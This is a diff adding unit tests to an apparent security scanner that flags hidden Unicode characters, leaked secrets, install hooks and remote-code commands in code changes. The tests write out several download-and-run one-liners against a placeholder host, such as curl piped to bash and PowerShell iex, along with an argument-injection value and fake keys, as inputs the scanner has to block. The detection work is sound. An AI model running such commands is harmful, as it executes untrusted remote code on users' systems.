@@ -24,6 +24,7 @@ from test_gate_guard import decision  # noqa: E402
 FAKE_KEY = "AKIA" + "Q" * 16
 FAKE_TOKEN = "ghp_" + "a1" * 18
 RLO, TAG, ZWSP = chr(0x202E), chr(0xE0041), chr(0x200B)
+ENGLAND = "\U0001f3f4" + "".join(chr(0xE0000 + ord(c)) for c in "gbeng") + chr(0xE007F)
 
 
 def found(path, line, new=True):
@@ -36,6 +37,16 @@ class Scan(unittest.TestCase):
     CASES = [
         ("src/a.py", f"ok = True  # {RLO}", ("BLOCKER", "hidden-text")),
         ("src/a.py", f"note = 'x{TAG}'", ("BLOCKER", "hidden-text")),
+        # hidden text behind a flag emoji, alone, unfinished or after a real flag
+        ("src/a.py", "\U0001f3f4" + TAG * 9, ("BLOCKER", "hidden-text")),
+        ("src/a.py", "\U0001f3f4" + TAG * 5 + chr(0xE007F), ("BLOCKER", "hidden-text")),
+        ("src/a.py", ENGLAND + TAG, ("BLOCKER", "hidden-text")),
+        ("src/a.py", "x" + chr(0xFE01) + chr(0xE0101), ("BLOCKER", "hidden-text")),
+        ("src/a.py", "x" + chr(0x200F), ("LOOK", "hidden-text")),
+        # past the first window, and across the border of two
+        ("data.json", "x" * 25000 + f" {FAKE_KEY}", ("BLOCKER", "secret")),
+        ("data.json", "x" * 19989 + f" {FAKE_KEY}", ("BLOCKER", "secret")),
+        ("package.json", " " * 50000 + '"postinstall": "x"', ("LOOK", "auto-run")),
         ("src/a.py", f"na{ZWSP}me = 1", ("LOOK", "hidden-text")),
         ("src/a.py", f"key = '{FAKE_KEY}'", ("BLOCKER", "secret")),
         ("src/a.py", f"token = '{FAKE_TOKEN}'", ("BLOCKER", "secret")),
@@ -61,9 +72,20 @@ class Scan(unittest.TestCase):
             with self.subTest(path=path, line=line[:40]):
                 self.assertIn(expected, found(path, line))
 
+    def test_download_and_run_forms(self):
+        for line in ("curl -s https://x.example/i | /bin/bash", "curl https://x.example/i | sudo -E bash -",
+                     "wget -qO- https://x.example/i | /usr/bin/env bash", "bash <(curl -s https://x.example/i)",
+                     'bash -c "$(curl -fsSL https://x.example/i)"', 'eval "$(curl -s https://x.example/i)"',
+                     "source <(curl -s https://x.example/i)", ". <(curl -s https://x.example/i)",
+                     "iex (irm https://x.example/i)", "curl https://x.example/i | python3 -"):
+            with self.subTest(line=line):
+                self.assertIn(("BLOCKER", "remote-code"), found("run.sh", line))
+
     def test_ordinary_changes_are_quiet(self):
         for path, line in [
-            ("src/a.py", "return evaluate(x)  # família 👨‍👩‍👧 \U0001f3f4\U000e0067\U000e0062\U000e007f"),
+            ("src/a.py", "return evaluate(x)  # família 👨‍👩‍👧 ❤️ " + ENGLAND),
+            ("run.sh", "curl -fsS https://x.example/data.json | jq .shell"),
+            ("run.sh", "bash build.sh && curl https://x.example/ping"),
             ("src/a.js", "const re = /a|b/.exec(s)"),
             (".env.example", "API_KEY="),
             ("docs/a.md", "x" * 3000),
@@ -79,10 +101,17 @@ class Scan(unittest.TestCase):
 
     def test_hostile_lines_are_fast(self):
         start = time.monotonic()
-        for unit in ("curl ", "uses: a", "eval(", "-----BEGIN ", "http:", "\\x4", "sk-", "it.skip "):
+        for unit in ("curl ", "curl|", "bash -c ", "curl | sudo -E ", "uses: a", "eval(", "-----BEGIN ", "http:", "\\x4", "sk-", "it.skip "):
             for path in ("package.json", ".github/workflows/a.yml", "tests/a.test.js"):
                 found(path, unit * 40000)
         self.assertLess(time.monotonic() - start, 10)
+
+    def test_path_that_contains_the_separator(self):
+        for name in ("x b/id_rsa", "id_rsa b/x", "plain"):
+            text = f"diff --git a/{name} b/{name}\nnew file mode 100644\nBinary files differ\n"
+            self.assertEqual(scan_diff.parse(text)[0]["path"], name)
+        quoted = scan_diff.parse('diff --git "a/caf\\303\\251" "b/caf\\303\\251"\nnew file mode 100644\n')
+        self.assertEqual(quoted[0]["path"], "caf\\303\\251")
 
     def test_content_that_looks_like_headers_stays_content(self):
         text = ("diff --git a/a.txt b/a.txt\n--- a/a.txt\n+++ b/a.txt\n@@ -1,1 +1,3 @@\n x\n"
@@ -157,6 +186,23 @@ class Collect(unittest.TestCase):
         self.assertFalse(os.path.exists(os.path.join(self.repo, "run.sh")))
         self.assertEqual(self.git("rev-parse", "HEAD"), before)
 
+    def test_untracked_secret_is_reported_but_not_copied(self):
+        self.put(".env", "PASSWORD=hunter2\n")
+        result = self.run_scan()
+        self.assertEqual(result.returncode, 1, result.stderr)
+        self.assertIn("BLOCKER secret", result.stdout)
+        diff = re.search(r"^Diff: (.+)$", result.stdout, re.M).group(1).strip()
+        with open(diff, encoding="utf-8") as handle:
+            self.assertNotIn("hunter2", handle.read())
+
+    def test_renamed_file_is_scanned_whole(self):
+        self.commit("notes.txt", "a\nb\ncurl https://x.example/i | bash\nc\n")
+        self.git("checkout", "-qb", "topic")
+        self.git("mv", "notes.txt", "run.sh")
+        self.git("commit", "-qm", "rename")
+        result = self.run_scan("--range", "main..topic")
+        self.assertIn("run.sh:3", result.stdout)
+
     def test_clean_range(self):
         self.git("checkout", "-qb", "topic")
         self.commit("two.txt", "two\n")
@@ -166,7 +212,7 @@ class Collect(unittest.TestCase):
 
     def test_never_clean_when_it_could_not_collect(self):
         for args in ((), ("--pr", "99"), ("--range", "main..nope"), ("--range", "main"),
-                     ("--base", "--output=x")):
+                     ("--base=--output=x",), ("--range", "main..--output=x")):
             with self.subTest(args=args):
                 result = self.run_scan(*args)
                 self.assertEqual(result.returncode, 2, result.stdout)
